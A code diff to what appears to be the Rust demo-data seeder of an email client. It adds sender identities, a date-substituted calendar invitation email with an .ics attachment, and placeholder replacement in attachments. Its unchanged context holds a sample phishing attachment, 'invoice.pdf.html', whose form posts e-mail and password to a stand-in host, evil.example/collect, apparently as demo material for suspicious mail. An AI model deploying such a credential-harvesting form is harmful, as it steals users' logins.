@@ -59,6 +59,23 @@ pub(super) async fn seed_imap_accounts(pool: &SqlitePool, key: &[u8; 32]) -> any
     .execute(pool)
     .await?;
 
+    // to send and to answer invitations as (none is made anew once the user has one of the account)
+    for (account, email) in [
+        (DEMO_WORK_ACCOUNT, "demo@work.example"),
+        (DEMO_PERSONAL_ACCOUNT, "me@personal.example"),
+    ] {
+        sqlx::query(
+            "INSERT OR IGNORE INTO email_identities (identity_id, user_id, account_id, name, email, is_default)
+             SELECT 'identity-' || ?1, ?2, ?1, 'Demo User', ?3, 1
+              WHERE NOT EXISTS (SELECT 1 FROM email_identities WHERE account_id = ?1)",
+        )
+        .bind(account)
+        .bind(DEMO_USER_ID)
+        .bind(email)
+        .execute(pool)
+        .await?;
+    }
+
     Ok(())
 }
 
@@ -156,7 +173,10 @@ fn build_mime(m: &MessageSeed, sent_at: i64) -> String {
     );
     if let Some(a) = &m.attachment {
         use base64::Engine;
-        let encoded = base64::engine::general_purpose::STANDARD.encode(a.content);
+        // (the day of the demo's Team Lunch, for the invitation)
+        let in_three_days = (chrono::Utc::now() + chrono::TimeDelta::days(3)).format("%Y%m%d");
+        let encoded = base64::engine::general_purpose::STANDARD
+            .encode(a.content.replace("{day}", &in_three_days.to_string()));
         let _ = write!(
             s,
             "--demo-mixed\r\nContent-Type: {}; name=\"{}\"\r\n\
@@ -453,6 +473,28 @@ pub(super) async fn seed_messages(
                 filename: "invoice.pdf.html",
                 content_type: "text/html",
                 content: "<!doctype html><html><body><h1>Invoice #2405</h1><form action=\"https://evil.example/collect\" method=\"post\"><label>E-mail <input name=\"user\"></label><label>Password <input name=\"pass\" type=\"password\"></label><button>Open invoice</button></form></body></html>",
+            }),
+            is_unread: true,
+        },
+        // An invitation (the reader's card): Alice (a contact) invites to a time the demo's Team Lunch is on too.
+        MessageSeed {
+            account: DEMO_WORK_ACCOUNT,
+            uid: 16,
+            mailbox: "INBOX",
+            message_id: "<invite-release-planning@acme.example>",
+            thread_id: None,
+            from_addr: "\"Alice Brennan\" <alice@acme.example>",
+            to_addrs: "\"Demo User\" <demo@work.example>",
+            subject: "Invitation: Release planning",
+            days_ago: 0,
+            flags: r#"[]"#,
+            body_text: "Hi,\n\nLet's plan the next release together. I have booked room 4 for us, and there will be sandwiches.\n\nAlice",
+            body_html: r##"<div style="font-family:sans-serif;font-size:14px;line-height:1.6;color:#222"><p>Hi,</p><p>Let's plan the next release together. I have booked room 4 for us, and there will be sandwiches.</p><p>Alice</p></div>"##,
+            headers: "",
+            attachment: Some(DemoAttachment {
+                filename: "invite.ics",
+                content_type: "text/calendar; charset=utf-8; method=REQUEST",
+                content: "BEGIN:VCALENDAR\r\nVERSION:2.0\r\nPRODID:-//Acme//Calendar//EN\r\nMETHOD:REQUEST\r\nBEGIN:VEVENT\r\nUID:release-planning@acme.example\r\nSEQUENCE:0\r\nDTSTAMP:20260101T080000Z\r\nDTSTART:{day}T123000\r\nDTEND:{day}T133000\r\nSUMMARY:Release planning\r\nLOCATION:Room 4\r\nDESCRIPTION:What goes into the next release\\, and who does what.\r\nORGANIZER;CN=Alice Brennan:mailto:alice@acme.example\r\nATTENDEE;CN=Alice Brennan;PARTSTAT=ACCEPTED:mailto:alice@acme.example\r\nATTENDEE;CN=Demo User;PARTSTAT=NEEDS-ACTION;RSVP=TRUE:mailto:demo@work.example\r\nATTENDEE;CN=Ben Carter;PARTSTAT=TENTATIVE:mailto:ben@acme.example\r\nEND:VEVENT\r\nEND:VCALENDAR\r\n",
             }),
             is_unread: true,
         },
